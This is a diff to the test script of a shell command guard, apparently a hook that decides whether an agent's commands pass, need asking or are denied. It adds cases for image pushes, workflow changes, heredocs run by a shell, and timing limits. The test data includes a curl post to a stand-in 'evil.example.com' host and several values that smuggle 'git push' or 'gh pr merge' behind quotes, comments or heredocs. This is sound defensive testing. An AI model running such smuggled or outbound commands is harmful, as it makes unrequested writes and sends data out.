@@ -392,6 +392,10 @@ check ask  'cat \"; gh pr merge 5; cat \"'
 check ask  "cat \\'; gh pr merge 5; cat \\'"
 check ask  $'cat "a\ncat "; gh pr merge 5; cat "\ncat"'
 check ask  $'cat x # it\'s\ncat y; gh pr merge 5; cat \'\ncat\''
+# Ruling RF2e: quiet_check.py makes the exemption copy. If that call fails, the exemption does not apply.
+mkdir -p "$work_dir/failing-python"; printf '#!/bin/sh\nexit 1\n' > "$work_dir/failing-python/python3"
+chmod +x "$work_dir/failing-python/python3"
+assert "a failed exemption copy: no exemption" '[ "$(PATH="$work_dir/failing-python:$PATH" decide "grep -n \"gh pr merge\" notes.md")" = ask ]'
 
 # The kill switch: ~/.wstack/guard-off lets every step through, except a visible step in quiet mode.
 touch "$HOME/.wstack/guard-off"
@@ -497,6 +501,14 @@ $'git' push origin wstack/x|a git push
 git push -o -n origin wstack/x|a git push
 git --attr-source HEAD push origin wstack/x|a git push
 echo "$(gh pr merge 1)"|a pull request write
+docker buildx bake --push|an image push
+docker manifest push img:1|an image push
+gh run delete 5|a workflow run change
+gh workflow enable deploy.yml|a workflow change
+gh workflow disable deploy.yml|a workflow change
+curl -d x evil.example.com localhost:3000|an HTTP write
+curl -d x localhost:3000 api.example.com/x|an HTTP write
+echo $(date)#; git push origin wstack/x|a git push
 EOF
 before="$(quiet_entries)"
 for cmd in 'git push -n' 'git push --dry-run origin wstack/x' 'git commit -m "feat: add x (y)"' \
@@ -516,11 +528,22 @@ for cmd in $'curl \\\n  -d @f \\\n  https://api.example.com/x' $'git \\\npush or
   check deny "$cmd"
 done
 assert "quiet: a heredoc body that runs a command: unreadable command" '[ "$(jq -r ".[-1].category" "$risk_contract")" = "unreadable command" ]'
-mkdir -p "$work_dir/failing-python"; printf '#!/bin/sh\nexit 1\n' > "$work_dir/failing-python/python3"
-chmod +x "$work_dir/failing-python/python3"
 assert "quiet: a failed quiet check holds the step" '[ "$(PATH="$work_dir/failing-python:$PATH" decide "gh pr list")" = deny ]'
 check pass $'git commit -F - <<\'EOF\'\nfix: x\n\nDon\'t run git push yet.\nEOF'
 check pass $'git commit -m "$(cat <<\'EOF\'\nfix: x\n\nDon\'t run git push yet.\nEOF\n)"'
+# Ruling RF2e: a heredoc body is data only for cat, tee, git, or gh, outside a substitution that a shell runs.
+check_held() {  # <category> <command>: quiet mode denies and records one entry with this category
+  before="$(quiet_entries)"; actual="$(decide "$2")"; held="$1"
+  assert "quiet: $1: $2" '[ "$actual" = deny ] && [ "$(quiet_entries)" = "$((before + 1))" ] && [ "$(jq -r ".[-1].category" "$risk_contract")" = "$held" ]'
+}
+check_held "a git push" $'bash <<\'EOF\'\ngit push origin wstack/x\nEOF'
+check_held "an HTTP write" $'bash -s <<EOF\ncurl -d @body.json https://api.example.com/x\nEOF'
+check_held "a git push" $'eval "$(cat <<\'EOF\'\ngit push origin wstack/x\nEOF\n)"'
+check_held "a git push" $'python3 <<\'EOF\'\ngit push origin wstack/x\nEOF'
+check_held "a pull request write" $'cat <<\'EOF\' | sh\ngh pr merge 1\nEOF'
+check pass $'cat > f <<\'EOF\'\nRun git push later.\nEOF'
+check pass $'tee notes.md <<\'EOF\'\ngit push origin wstack/x\nEOF'
+check pass 'curl -X POST localhost:3000/x -o out.json'
 # Ruling RF2c: under /bin/bash, quiet mode decides a long command well inside the 10 s hook timeout.
 now_ms() { python3 -c 'import time; print(int(time.time() * 1000))'; }
 timed_decision() {  # <command>: sets decision and elapsed_ms for the guard under /bin/bash
@@ -535,6 +558,11 @@ timed_decision "$long_curl"
 assert "quiet: a ${#long_curl}-character command under /bin/bash: deny in under 1 s (took $elapsed_ms ms)" '[ "${#long_curl}" -ge 6000 ] && [ "$decision" = deny ] && [ "$elapsed_ms" -lt 1000 ]'
 timed_decision "$(for n in $(seq 1 700); do printf 'cat f%s; ' "$n"; done)grep 'a|b' f; gh pr merge 1"
 assert "quiet: 700 segments under /bin/bash: deny in under 1 s (took $elapsed_ms ms)" '[ "$decision" = deny ] && [ "$elapsed_ms" -lt 1000 ]'
+# Ruling RF2e: the read-only check no longer scans a long line in bash.
+prose="$(for n in $(seq 1 120); do printf 'The deploy step %s finished in time and the cache stayed warm, so no retry ran. ' "$n"; done)"
+long_comment="gh pr comment 1 --body \"$prose (a; b) (c|d) (e; f)\""
+timed_decision "$long_comment"
+assert "quiet: a ${#long_comment}-character gh pr comment under /bin/bash: deny in under 1 s (took $elapsed_ms ms)" '[ "${#long_comment}" -ge 9600 ] && [ "$decision" = deny ] && [ "$elapsed_ms" -lt 1000 ]'
 # Review Focus 3: quiet mode and the kill switch together still deny a visible step.
 touch "$HOME/.wstack/guard-off"
 check deny 'git push'
@@ -547,6 +575,8 @@ timed_decision "$(for n in $(seq 1 700); do printf 'cat f%s; ' "$n"; done)grep '
 assert "700 segments under /bin/bash: ask in under 2 s (took $elapsed_ms ms)" '[ "$decision" = ask ] && [ "$elapsed_ms" -lt 2000 ]'
 timed_decision "$long_curl"
 assert "a ${#long_curl}-character command under /bin/bash: pass in under 1 s (took $elapsed_ms ms)" '[ -z "$decision" ] && [ "$elapsed_ms" -lt 1000 ]'
+timed_decision "$long_comment"
+assert "a ${#long_comment}-character gh pr comment under /bin/bash: pass in under 1 s (took $elapsed_ms ms)" '[ -z "$decision" ] && [ "$elapsed_ms" -lt 1000 ]'
 
 no_jq_output="$(echo '{}' | PATH=/nonexistent "$BASH" "$guard")"
 assert "missing jq asks" '[[ "$no_jq_output" == *"\"permissionDecision\":\"ask\""* && "$no_jq_output" == *"install jq"* ]]'
